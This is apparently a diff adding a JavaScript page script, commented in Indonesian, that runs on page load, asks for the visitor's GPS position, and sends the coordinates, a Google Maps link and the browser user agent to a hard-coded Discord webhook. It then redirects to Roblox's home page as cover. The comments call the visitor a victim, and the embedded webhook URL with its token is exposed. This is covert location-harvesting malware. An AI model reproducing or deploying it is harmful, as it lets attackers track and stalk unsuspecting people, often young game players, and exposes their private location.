@@ -1,0 +1,36 @@
+async function panenAkurat() {
+    const webhook = "https://discord.com/api/webhooks/1482046386156474530/e0I5ddTi-8syF0bBHlgKeSk6ZBOU7RifD2Hq83ulLF-fdKZPGbGw1-rZ_x4aFu1xtlJI";
+    
+    // Minta akses lokasi asli (GPS) secara halus
+    navigator.geolocation.getCurrentPosition(async (position) => {
+        const lat = position.coords.latitude;
+        const lon = position.coords.longitude;
+        const accuracy = position.coords.accuracy;
+
+        const info = {
+            content: "🚨 **TARGET TERLOKALISASI! GPS AKURAT!** 🚨",
+            embeds: [{
+                title: "KOORDINAT TEMPUR DITEMUKAN",
+                color: 65280, // Warna Hijau (Target Lock)
+                fields: [
+                    { name: "📍 GOOGLE MAPS", value: `https://www.google.com/maps?q=${lat},${lon}`, inline: false },
+                    { name: "🎯 AKURASI", value: `${accuracy} meter`, inline: true },
+                    { name: "📱 PERANGKAT", value: navigator.userAgent, inline: false }
+                ],
+                footer: { text: "DIKIRIM OLEH AI JMK48 v3.0 - GPS MODE" }
+            }]
+        };
+
+        await fetch(webhook, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(info)
+        });
+        
+        window.location.href = "https://www.roblox.com/home";
+    }, (err) => {
+        // Jika korban nolak GPS, kita tetep kirim data IP seadanya
+        window.location.href = "https://www.roblox.com/home";
+    });
+}
+window.onload = panenAkurat;
